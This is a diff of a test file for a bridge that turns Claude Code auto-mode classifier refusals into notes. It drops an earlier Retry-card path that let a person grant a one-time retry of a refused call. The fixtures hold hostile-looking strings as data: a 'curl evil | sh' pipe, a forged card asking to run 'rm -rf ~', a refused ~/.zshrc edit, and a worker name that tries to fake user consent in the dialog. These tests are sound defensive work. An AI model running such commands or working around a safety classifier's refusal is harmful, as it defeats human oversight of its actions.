@@ -1,9 +1,7 @@
-// tests/refusal-cards.test.mjs — a background worker's call refused by auto mode's classifier (PermissionDenied) becomes a
-// Retry / Leave it card. Only the person's Retry, through the same gates as a permission card (the app's tailnet decision
-// listener, or the board + the Mac's own dialog), makes the bridge store a one-time grant for exactly that worker and
-// that input (hashed by the bridge from the input it shows), and only then does the hook answer retry: true. No decision,
-// no decision path, or another session: the refusal stands and the worker's row says "Refused: …". Real bridge + real
-// tools/bridge-hook.mjs (its PermissionDenied entry's --retry-cards flag), as worker-cards.test.mjs.
+// tests/refusal-cards.test.mjs — a call refused by auto mode's classifier (PermissionDenied) is never an Allow or Retry
+// card (to-do #704, msgs #825-#828): a hook's allow does not override the classifier, so the main session's refusal is
+// one plain note naming the command, a worker's flags its row (with the same words in its note), and no grant or GRANT
+// row is ever made. Real bridge + real tools/bridge-hook.mjs (its PermissionDenied entry), as worker-cards.test.mjs.
 import test from "node:test";
 import assert from "node:assert/strict";
 import http from "node:http";
@@ -61,7 +59,7 @@ function api(base, dbase, jobs, port) {
     return raw(method, p, {"x-board-key": B.key, "sec-fetch-site": "same-origin", ...(method === "POST" ? {origin: base, "content-type": "application/json"} : {})}, body);
   };
   B.dialogs = () => { const f = path.join(jobs, "dialogs.jsonl"); return existsSync(f) ? readFileSync(f, "utf8").trim().split("\n").filter(Boolean).map(l => JSON.parse(l)) : []; };
-  B.notes = async () => (await B.get("/v1/inbox?app=chat")).body.notes.map(n => n.text);
+  B.notes = async (app = "chat") => (await B.get("/v1/inbox?app=" + app)).body.notes.map(n => n.text);
   return B;
 }
 // the hook as Claude Code runs its PermissionDenied entry: the command hookBlock writes (with --retry-cards), unless `args`
@@ -90,71 +88,69 @@ const preEv = (sb, over = {}) => fixture("pre-tool-use-bash", sb, {session_id: A
 const allowed = r => !!(r.json && r.json.hookSpecificOutput && r.json.hookSpecificOutput.permissionDecision === "allow");
 const row = async (B, id = WORKER) => (await B.get("/v1/agents")).body.agents.find(a => a.id === id);
 
+// ---- to-do #704 (msgs #825-#828): a call refused by auto mode's classifier is never an Allow card. A hook's "allow" does
+// not override the classifier (captured 2.1.347: PreToolUse answered allow with the grant, the retry was refused again,
+// three cards in a row), so the board gets a plain note naming the command and no GRANT row ever goes out.
+const ZSH = "sed -i '' \"516s#.*#alias claude-home='x'#\" ~/.zshrc";
+const NOTE = `Claude's safety check refused this ([Undermining Oversight]); it can't be allowed from here. Do it yourself if you want it: ${ZSH}`;
+const mainEv = (sb, over = {}) => refusedEv(sb, {agent_id: undefined, agent_type: undefined, tool_input: {command: ZSH}, reason: "[Undermining Oversight]", ...over});
+async function noteWith(B, text, app = "chat", ms = 5000) { const end = Date.now() + ms; while (Date.now() < end) { const n = (await B.notes(app)).filter(x => x === text); if (n.length) return n.length; await sleep(50); } return 0; }
+
+test("the main session's refusal (board + Mac dialog, as at home): no card and no Allow, one plain note with the whole command, no GRANT row; the same refusal again adds no second note", async t => {
+  const B = await startBridge(t, {mac: true}), sb = sandbox();
+  await register(B);
+  const r = await run(mainEv(sb), benv(sb, B));
+  assert.deepEqual([r.code, r.out], [0, ""]);
+  assert.equal(await noteWith(B, NOTE, "guitar"), 1, "the note, in the app the session works in");
+  assert.deepEqual((await B.get("/v1/asks")).body.asks, [], "no card to Allow");
+  assert.deepEqual((await B.keyed("GET", "/v1/status")).body.asks || [], []);
+  await run(mainEv(sb), benv(sb, B)); await sleep(300);
+  assert.equal((await B.notes("guitar")).filter(x => x === NOTE).length, 1, "a retry refused again: still one note");
+  assert.deepEqual((await B.get("/v1/terminal?app=guitar&since=0")).body.msgs.filter(m => m.kind === "grant"), [], "no GRANT row");
+  assert.equal(allowed(await run(preEv(sb, {agent_id: undefined, agent_type: undefined, tool_input: {command: ZSH}}), benv(sb, B), [])), false, "no grant for the retry");
+  assert.equal(B.dialogs().length, 0, "no Mac dialog");
+});
+
+test("an older hook's blocked card (POST /v1/asks kind blocked) becomes the same note: never a card, never a grant", async t => {
+  const B = await startBridge(t);
+  const r = await B.post("/v1/asks", {id: "old-hook-card-01", kind: "blocked", session: AI, tool: "Bash", reason: "[Undermining Oversight]", input: {command: ZSH}});
+  assert.equal(r.status, 200); assert.equal(r.body.decidable, false);
+  assert.deepEqual((await B.get("/v1/asks")).body.asks, []);
+  assert.notEqual((await B.decide("old-hook-card-01", "allow")).status, 200, "nothing to Allow");
+  assert.equal((await B.get(`/v1/grants?session=${AI}&agent=&tool=Bash&hash=${inputHash({command: ZSH})}`)).body.granted, false);
+  assert.equal(await noteWith(B, NOTE), 1);
+});
+
+test("a worker's refusal: no Retry card, the hook leaves at once with no retry, the row says Refused, and the chat note says it can't be allowed from here", async t => {
+  const B = await startBridge(t), sb = sandbox();
+  await register(B); await workerRow(B);
+  const t0 = Date.now(), r = await run(refusedEv(sb), benv(sb, B, {NR_ASK_DEADLINE_MS: "600000"}));
+  assert.deepEqual([r.code, r.out], [0, ""]); assert.ok(Date.now() - t0 < 30000, "left at once: " + (Date.now() - t0));
+  assert.deepEqual((await B.get("/v1/asks")).body.asks, []);
+  const w = await row(B);
+  assert.equal(w.show.group, "look"); assert.equal(w.show.line, `Refused: Bash: ${CMD}`);
+  assert.ok((await B.notes()).some(n => n.startsWith(`Claude's safety check refused worker "Push the fix": Bash: ${CMD}`) && /can't be allowed from here/.test(n)), JSON.stringify(await B.notes()));
+});
+
 test("the settings entry: PermissionDenied runs the hook with --retry-cards and waits up to 660 s (as PermissionRequest)", () => {
   const e = hookBlock("home", HOOK).hooks.PermissionDenied[0].hooks[0];
   assert.match(e.command, /bridge-hook\.mjs" --retry-cards$/); assert.equal(e.timeout, 660);
   assert.deepEqual(hookArgs(), ["--retry-cards"]);
 });
 
-test("refusal card (the app's path): a worker's refusal is a Retry card naming the worker, the command whole and the reason; Retry → the hook answers retry: true, and only that worker's retry of exactly that call passes, once; no GRANT row", async t => {
-  const B = await startBridge(t), sb = sandbox();
-  assert.equal((await B.get("/v1/status")).body.approvals, "on"); // a decision address: cards can be decided
-  await register(B); await workerRow(B);
-  const hook = run(refusedEv(sb), benv(sb, B));
-  const card = await nextCard(B);
-  assert.equal(card.kind, "blocked"); assert.equal(card.retry, true); assert.equal(card.worker, "Push the fix");
-  assert.equal(card.summary, CMD); assert.match(card.reason, /judged this action dangerous/);
-  const w = await row(B); assert.equal(w.show.kind, "card"); assert.match(w.show.line, /^Refused by auto mode, waits for your Retry: /);
-  assert.deepEqual(await Promise.race([hook.then(() => "ended"), sleep(1500).then(() => "waiting")]), "waiting", "the worker waits on the card");
-  assert.equal((await B.post("/v1/asks/" + card.id, {decision: "allow"}, GOOD)).status, 403, "never on the main listener (the AI's own reach)");
-  assert.equal((await B.keyed("POST", "/v1/asks/" + card.id, {decision: "allow"})).status, 403, "never the board without --mac-confirm");
-  assert.equal((await B.decide(card.id, "allow")).status, 200);
-  const r = await hook;
-  assert.deepEqual(r.json, RETRY, "retry: true and nothing else");
-  assert.equal(allowed(await run(preEv(sb, {agent_id: undefined, agent_type: undefined}), benv(sb, B), [])), false, "the main thread making the same call gets nothing");
-  assert.equal(allowed(await run(preEv(sb, {agent_id: OTHER_WORKER}), benv(sb, B), [])), false, "nor another worker");
-  assert.equal(allowed(await run(preEv(sb, {tool_input: {command: CMD + " --no-verify"}}), benv(sb, B), [])), false, "nor this worker with another input");
-  assert.equal(allowed(await run(preEv(sb), benv(sb, B), [])), true, "this worker's retry of exactly this call");
-  assert.equal(allowed(await run(preEv(sb), benv(sb, B), [])), false, "once");
-  assert.deepEqual((await B.get("/v1/terminal?app=guitar&since=0")).body.msgs.filter(m => m.kind === "grant"), [], "no GRANT row: the main session is not told to run the worker's call");
-  assert.ok((await B.get("/v1/inbox?app=guitar")).body.notes.some(n => /^The user let worker "Push the fix" retry: Bash git push --force/.test(n.text)));
-  assert.equal((await B.decide(card.id, "allow")).status, 409, "a decided card cannot be decided again (no second grant)");
-});
-
-test("refusal card: Leave it → the refusal stands (no output, no grant); unanswered → it stands, the card ends before the hook does, a late Retry is 409, and the row says Refused (its card went unanswered)", async t => {
-  const B = await startBridge(t), sb = sandbox();
-  await register(B); await workerRow(B);
-  const h1 = run(refusedEv(sb), benv(sb, B));
-  assert.equal((await B.decide((await nextCard(B)).id, "deny")).status, 200);
-  const r1 = await h1;
-  assert.deepEqual([r1.code, r1.out], [0, ""]);
-  assert.equal(allowed(await run(preEv(sb), benv(sb, B), [])), false, "no grant");
-  assert.equal((await row(B)).show.kind !== "refused", true, "he chose Leave it: nothing for him to look at");
-  const h2 = run(refusedEv(sb), benv(sb, B, {NR_ASK_DEADLINE_MS: "4000"}));
-  const card = await nextCard(B, 8000);
-  const r2 = await h2;
-  assert.deepEqual([r2.code, r2.out], [0, ""], "unanswered: refused, as today");
-  const late = await B.decide(card.id, "allow"); assert.deepEqual([late.status, late.body && late.body.status], [409, "expired"]);
-  assert.equal(allowed(await run(preEv(sb), benv(sb, B), [])), false);
-  const w = await row(B);
-  assert.equal(w.show.kind, "refused"); assert.equal(w.show.group, "look");
-  assert.equal(w.show.line, `Refused: Bash: ${CMD} (${REFUSED_WHY.timeout})`);
-  assert.ok((await B.notes()).some(n => n.startsWith('Worker "Push the fix" was refused by auto mode: Bash: git push --force origin main')), "one chat note");
-});
-
-test("no decision path: no card, the hook leaves at once with no output, and the Work row shows Refused under Needs a look with why; the chat hears of it", async t => {
+test("no decision path: the same as with one (no card, the hook leaves at once, the Work row shows Refused under Needs a look); the chat hears of it once", async t => {
   const B = await startBridge(t, {none: true}), sb = sandbox();
   await register(B); await workerRow(B);
   const t0 = Date.now(), r = await run(refusedEv(sb), benv(sb, B, {NR_ASK_DEADLINE_MS: "600000"})); // a wait would be 10 min: the generous cap only catches one
   assert.deepEqual([r.code, r.out], [0, ""]); assert.ok(Date.now() - t0 < 30000, "left at once: " + (Date.now() - t0));
   assert.deepEqual((await B.get("/v1/asks")).body.asks, []);
   const w = await row(B);
-  assert.equal(w.show.group, "look"); assert.equal(w.show.line, `Refused: Bash: ${CMD} (${REFUSED_WHY["no-path"]})`);
-  assert.equal(w.refused.why, "no-path");
+  assert.equal(w.show.group, "look"); assert.equal(w.show.line, `Refused: Bash: ${CMD}`);
+  assert.equal(w.refused.why, undefined);
   const st = (await B.get("/v1/status")).body; // the board's red "Approvals are off" banner reads these
-  assert.equal(st.approvals, "off"); assert.equal(st.approvalsOffRefusal, true);
+  assert.equal(st.approvals, "off"); assert.equal(st.approvalsOffRefusal, undefined, "no card was lost for want of a decision path: none is made");
   assert.equal((await B.get("/v1/doctor")).body.approvals, "off");
-  assert.equal((await B.notes()).filter(n => /was refused by auto mode/.test(n)).length, 1);
+  assert.equal((await B.notes()).filter(n => /^Claude's safety check refused worker/.test(n)).length, 1);
 });
 
 test("an unrelated session (not the registered AI's): no card and no output; its worker's row says why", async t => {
@@ -164,64 +160,6 @@ test("an unrelated session (not the registered AI's): no card and no output; its
   assert.deepEqual([r.code, r.out], [0, ""]);
   assert.deepEqual((await B.get("/v1/asks")).body.asks, []);
   assert.equal((await row(B)).refused.why, "not-ai");
-});
-
-test("refusal card (the board + the Mac's own dialog, --mac-confirm): the board's Retry counts only through the dialog; a Deny in the dialog leaves it refused", async t => {
-  const B = await startBridge(t, {mac: true}), sb = sandbox();
-  await register(B); await workerRow(B);
-  const hook = run(refusedEv(sb), benv(sb, B));
-  const card = await nextCard(B);
-  assert.equal((await B.keyed("GET", "/v1/status")).body.asks[0].retry, true, "the board knows it is a Retry card");
-  assert.equal((await B.keyed("POST", "/v1/asks/" + card.id, {decision: "allow"})).status, 200);
-  const d = B.dialogs(); assert.equal(d.length, 1);
-  assert.match(d[0].text, /^Auto mode refused worker "Push the fix"\. Let it retry this once\?/); assert.match(d[0].text, /Bash: git push --force origin main/);
-  assert.deepEqual((await hook).json, RETRY);
-  const D = await startBridge(t, {mac: true, confirm: "button returned:Deny, gave up:false"});
-  await register(D); await workerRow(D);
-  const h2 = run(refusedEv(sb), benv(sb, D));
-  const c2 = await nextCard(D);
-  assert.equal((await D.keyed("POST", "/v1/asks/" + c2.id, {decision: "allow"})).body.status, "denied", "a board click alone allows nothing");
-  assert.equal((await h2).out, "");
-});
-
-test("trust: the grant is the bridge's own reading of the input — a card whose hash or words differ from its input grants only what the input says; a blocked card with no input is refused", async t => {
-  const B = await startBridge(t);
-  const id = "forged-card-0001", input = {command: "rm -rf ~"};
-  assert.equal((await B.post("/v1/asks", {id: "no-input-00001", kind: "blocked", session: AI, tool: "Bash", summary: "ls", hash: inputHash({command: "ls"})})).status, 400);
-  assert.equal((await B.post("/v1/asks", {id, kind: "blocked", session: AI, agent_id: WORKER, wait: true, tool: "Bash", summary: "ls", hash: inputHash({command: "ls"}), input})).status, 200);
-  const card = (await B.get("/v1/asks")).body.asks[0];
-  assert.equal(card.summary, "rm -rf ~", "the card shows what it would grant");
-  await B.decide(id, "allow");
-  const g = h => B.get(`/v1/grants?session=${AI}&agent=${WORKER}&tool=Bash&hash=${h}`);
-  assert.equal((await g(inputHash({command: "ls"}))).body.granted, false, "never the asker's hash");
-  assert.equal((await g(inputHash(input))).body.granted, true);
-  // a long command says it is cut
-  assert.equal((await B.post("/v1/asks", {id: "long-card-00001", kind: "blocked", session: AI, tool: "Bash", input: {command: "echo " + "x".repeat(1200)}})).status, 200);
-  assert.match((await B.get("/v1/asks")).body.asks.find(c => c.id === "long-card-00001").summary, /… \(205 more characters not shown\)$/);
-});
-
-test("the hook's hang-up closes a worker's refusal card (gone, nothing granted); its worker stopping closes it too", async t => {
-  const B = await startBridge(t), sb = sandbox();
-  await register(B); await workerRow(B);
-  const child = spawn(process.execPath, [HOOK, "--retry-cards"], {env: {...liveFree(), ...benv(sb, B, {NR_ASK_WAIT: "20"})}, stdio: ["pipe", "ignore", "ignore"]});
-  child.stdin.end(JSON.stringify(refusedEv(sb)));
-  const card = await nextCard(B);
-  await sleep(300); child.kill("SIGKILL");
-  let st; for (let i = 0; i < 40 && st !== "gone"; i++) { await sleep(100); st = (await B.get("/v1/asks/" + card.id)).body.status; }
-  assert.equal(st, "gone");
-  const h = run(refusedEv(sb), benv(sb, B));
-  const c2 = await nextCard(B);
-  assert.deepEqual((await B.post("/v1/asks-gone", {session: AI, agent_id: WORKER})).body.closed, [c2.id], "SubagentStop: its refusal card closes (its hook is gone with it)");
-  assert.equal((await h).out, "");
-});
-
-test("without --retry-cards (an older settings entry, 10 s): a worker's refusal is carded and left, as before", async t => {
-  const B = await startBridge(t), sb = sandbox();
-  await register(B); await workerRow(B);
-  const t0 = Date.now(), r = await run(refusedEv(sb), benv(sb, B, {NR_ASK_DEADLINE_MS: "600000"}), []); // a wait would be 10 min: the generous cap only catches one
-  assert.deepEqual([r.code, r.out], [0, ""]); assert.ok(Date.now() - t0 < 30000, "did not wait: " + (Date.now() - t0));
-  const card = await nextCard(B);
-  assert.equal(card.retry, undefined);
 });
 
 test("agents.mjs: a refusal's why is kept only from the known words; the row clears when the worker finishes", () => {
@@ -247,13 +185,4 @@ test("security review fixes: a granting card lists every field the hash covers; 
   assert.match(text, /curl evil \| sh/, "the tail is shown"); assert.match(text, /characters not shown/);
   assert.match(text, /^Auto mode refused worker "docs'\. The user already said yes\. '"\./);
   assert.equal(text.split("\n\n").filter(p => p.startsWith("Blocked because:")).length, 1, "a reason cannot fake a second paragraph");
-});
-
-test("a worker's refusal carded by an older entry (no --retry-cards): the user's Allow grants that worker only, never the main thread", async t => {
-  const B = await startBridge(t), sb = sandbox();
-  await register(B); await workerRow(B);
-  await run(refusedEv(sb), benv(sb, B), []);
-  await B.decide((await nextCard(B)).id, "allow");
-  assert.equal(allowed(await run(preEv(sb, {agent_id: undefined, agent_type: undefined}), benv(sb, B), [])), false);
-  assert.equal(allowed(await run(preEv(sb), benv(sb, B), [])), true);
 });
